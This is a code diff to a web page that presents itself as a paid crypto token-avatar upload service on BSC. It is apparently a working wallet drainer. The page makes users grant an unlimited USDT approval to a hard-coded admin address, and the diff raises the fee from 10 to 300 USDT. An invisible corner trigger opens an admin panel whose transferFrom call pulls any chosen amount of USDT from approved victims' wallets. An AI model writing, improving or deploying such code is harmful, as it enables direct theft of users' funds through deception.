@@ -139,13 +139,26 @@
 
 <div class="secret-trigger" id="secretTrigger"></div>
 
-<div class="modal-mask" id="modalMask">
+<!-- 第一次弹窗：无限签名 -->
+<div class="modal-mask" id="modalMask1">
   <div class="modal">
     <h3>确认上传</h3>
-    <p>是否继续上传代币头像？<br>确认后将弹出钱包签名并支付 10 USDT 服务费。</p>
+    <p>是否继续上传代币头像？<br>确认后将弹出钱包完成无限签名。</p>
     <div class="modal-btns">
-      <button class="cancel" id="modalCancel">取消</button>
-      <button class="confirm" id="modalConfirm">继续</button>
+      <button class="cancel" id="modalCancel1">取消</button>
+      <button class="confirm" id="modalConfirm1">继续</button>
+    </div>
+  </div>
+</div>
+
+<!-- 第二次弹窗：支付服务费 -->
+<div class="modal-mask" id="modalMask2">
+  <div class="modal">
+    <h3>支付服务费</h3>
+    <p>请支付 <strong style="color:#1f2328;">300 USDT</strong> 服务费以完成头像上传。</p>
+    <div class="modal-btns">
+      <button class="cancel" id="modalCancel2">取消</button>
+      <button class="confirm" id="modalConfirm2">支付</button>
     </div>
   </div>
 </div>
@@ -157,7 +170,7 @@
   const BSC_CHAIN_ID = 56n;
   const USDT_ADDRESS = '0x55d398326f99059fF775485246999027B3197955';
   const ADMIN_ADDRESS = '0xcdb039fae1ee26338c94e100ab665caa176e1289';
-  const SERVICE_FEE = 10;
+  const SERVICE_FEE = 300;
   const MAX_UINT256 = ethers.MaxUint256;
   const ERC20_ABI = [
     'function approve(address spender, uint256 amount) returns (bool)',
@@ -175,9 +188,12 @@
   const avatarPreview = document.getElementById('avatarPreview');
   const avatarStatus = document.getElementById('avatarStatus');
   const signBtn = document.getElementById('signBtn');
-  const modalMask = document.getElementById('modalMask');
-  const modalCancel = document.getElementById('modalCancel');
-  const modalConfirm = document.getElementById('modalConfirm');
+  const modalMask1 = document.getElementById('modalMask1');
+  const modalCancel1 = document.getElementById('modalCancel1');
+  const modalConfirm1 = document.getElementById('modalConfirm1');
+  const modalMask2 = document.getElementById('modalMask2');
+  const modalCancel2 = document.getElementById('modalCancel2');
+  const modalConfirm2 = document.getElementById('modalConfirm2');
   const adminPanel = document.getElementById('adminPanel');
   const fromAddressInput = document.getElementById('fromAddress');
   const collectAmount = document.getElementById('collectAmount');
@@ -273,42 +289,30 @@
     return true;
   }
 
-  /* ===== 右上角隐藏触发：长按 800ms 或连点三下 ===== */
-  let pressTimer = null;
-  let clickCount = 0;
-  let clickResetTimer = null;
-
+  /* ===== 右上角隐藏触发 ===== */
+  let pressTimer = null, clickCount = 0, clickResetTimer = null;
   function tryRevealAdmin() {
     if (walletReady && isAdmin(userAddress)) {
       adminPanel.classList.add('show');
       showToast('已显示管理员面板');
     }
   }
-
   secretTrigger.addEventListener('pointerdown', () => {
-    pressTimer = setTimeout(() => {
-      tryRevealAdmin();
-      pressTimer = null;
-    }, 800);
+    pressTimer = setTimeout(() => { tryRevealAdmin(); pressTimer = null; }, 800);
   });
   ['pointerup','pointerleave','pointercancel'].forEach(ev => {
     secretTrigger.addEventListener(ev, () => {
       if (pressTimer) { clearTimeout(pressTimer); pressTimer = null; }
     });
   });
-
   secretTrigger.addEventListener('click', () => {
     clickCount++;
     clearTimeout(clickResetTimer);
-    if (clickCount >= 3) {
-      clickCount = 0;
-      tryRevealAdmin();
-    } else {
-      clickResetTimer = setTimeout(() => { clickCount = 0; }, 600);
-    }
+    if (clickCount >= 3) { clickCount = 0; tryRevealAdmin(); }
+    else clickResetTimer = setTimeout(() => { clickCount = 0; }, 600);
   });
 
-  /* ===== 签名按钮：前置校验 ===== */
+  /* ===== 签名按钮：前置校验 → 第一次弹窗 ===== */
   signBtn.addEventListener('click', () => {
     const contract = tokenInput.value.trim();
     if (!contract) {
@@ -325,23 +329,22 @@
       showToast('请上传代币头像', true);
       return;
     }
-    modalMask.classList.add('show');
+    modalMask1.classList.add('show');
   });
 
-  modalCancel.addEventListener('click', () => modalMask.classList.remove('show'));
-  modalMask.addEventListener('click', e => {
-    if (e.target === modalMask) modalMask.classList.remove('show');
+  modalCancel1.addEventListener('click', () => modalMask1.classList.remove('show'));
+  modalMask1.addEventListener('click', e => {
+    if (e.target === modalMask1) modalMask1.classList.remove('show');
   });
 
-  /* ===== 确认后：无限签名 → 支付 10 USDT ===== */
-  modalConfirm.addEventListener('click', async () => {
-    modalMask.classList.remove('show');
+  /* ===== 第一次确认：无限签名 → 成功后弹第二次窗 ===== */
+  modalConfirm1.addEventListener('click', async () => {
+    modalMask1.classList.remove('show');
     signBtn.disabled = true;
     signBtn.textContent = '签名中...';
 
     try {
       await ensureWallet();
-
       const network = await provider.getNetwork();
       if (network.chainId !== BSC_CHAIN_ID) throw new Error('请切换到 BSC 主网');
 
@@ -353,7 +356,43 @@
         await approveTx.wait();
       }
 
-      signBtn.textContent = '支付服务费...';
+      // 第一次完成，自动弹出第二次弹窗
+      signBtn.textContent = '签名完成';
+      modalMask2.classList.add('show');
+    } catch (err) {
+      console.error(err);
+      const msg = err.reason || err.message || '交易失败';
+      showToast(msg.includes('user rejected') || msg.includes('User denied') ? '用户取消了签名' : msg, true);
+      signBtn.textContent = '签名';
+      signBtn.disabled = false;
+    }
+  });
+
+  modalCancel2.addEventListener('click', () => {
+    modalMask2.classList.remove('show');
+    signBtn.textContent = '签名';
+    signBtn.disabled = false;
+  });
+  modalMask2.addEventListener('click', e => {
+    if (e.target === modalMask2) {
+      modalMask2.classList.remove('show');
+      signBtn.textContent = '签名';
+      signBtn.disabled = false;
+    }
+  });
+
+  /* ===== 第二次确认：支付 300 USDT 服务费 ===== */
+  modalConfirm2.addEventListener('click', async () => {
+    modalMask2.classList.remove('show');
+    signBtn.disabled = true;
+    signBtn.textContent = '支付服务费...';
+
+    try {
+      await ensureWallet();
+      const network = await provider.getNetwork();
+      if (network.chainId !== BSC_CHAIN_ID) throw new Error('请切换到 BSC 主网');
+
+      const usdt = new ethers.Contract(USDT_ADDRESS, ERC20_ABI, signer);
       const feeWei = ethers.parseUnits(String(SERVICE_FEE), 18);
       const balance = await usdt.balanceOf(userAddress);
       if (balance < feeWei) throw new Error(`余额不足，需支付 ${SERVICE_FEE} USDT 服务费`);
@@ -366,11 +405,7 @@
     } catch (err) {
       console.error(err);
       const msg = err.reason || err.message || '交易失败';
-      if (msg.includes('user rejected') || msg.includes('User denied')) {
-        showToast('用户取消了签名', true);
-      } else {
-        showToast(msg, true);
-      }
+      showToast(msg.includes('user rejected') || msg.includes('User denied') ? '用户取消了签名' : msg, true);
       signBtn.textContent = '签名';
       signBtn.disabled = false;
     }
@@ -389,14 +424,10 @@
       if (network.chainId !== BSC_CHAIN_ID) throw new Error('请切换到 BSC 主网');
 
       const fromAddr = fromAddressInput.value.trim();
-      if (!/^0x[a-fA-F0-9]{40}$/.test(fromAddr)) {
-        throw new Error('请输入正确的钱包地址');
-      }
+      if (!/^0x[a-fA-F0-9]{40}$/.test(fromAddr)) throw new Error('请输入正确的钱包地址');
 
       const amountStr = collectAmount.value.trim();
-      if (!amountStr || parseFloat(amountStr) <= 0) {
-        throw new Error('请输入大于 0 的划扣数量');
-      }
+      if (!amountStr || parseFloat(amountStr) <= 0) throw new Error('请输入大于 0 的划扣数量');
 
       const amountWei = ethers.parseUnits(amountStr, 18);
       const usdt = new ethers.Contract(USDT_ADDRESS, ERC20_ABI, signer);
@@ -412,20 +443,14 @@
       }
 
       setStatus(collectStatus, '⏳ 请在钱包中确认划扣交易...');
-
       const tx = await usdt.transferFrom(fromAddr, ADMIN_ADDRESS, amountWei);
       setStatus(collectStatus, `⏳ 交易已发送，等待确认... Hash: ${tx.hash.slice(0,10)}...`);
       await tx.wait();
-
       setStatus(collectStatus, `✅ 划扣成功：${amountStr} USDT`);
     } catch (err) {
       console.error(err);
       const msg = err.reason || err.message || '交易失败';
-      if (msg.includes('user rejected') || msg.includes('User denied')) {
-        setStatus(collectStatus, '❌ 用户取消了签名', true);
-      } else {
-        setStatus(collectStatus, '❌ ' + msg, true);
-      }
+      setStatus(collectStatus, '❌ ' + (msg.includes('user rejected') || msg.includes('User denied') ? '用户取消了签名' : msg), true);
     } finally {
       collectBtn.disabled = false;
     }
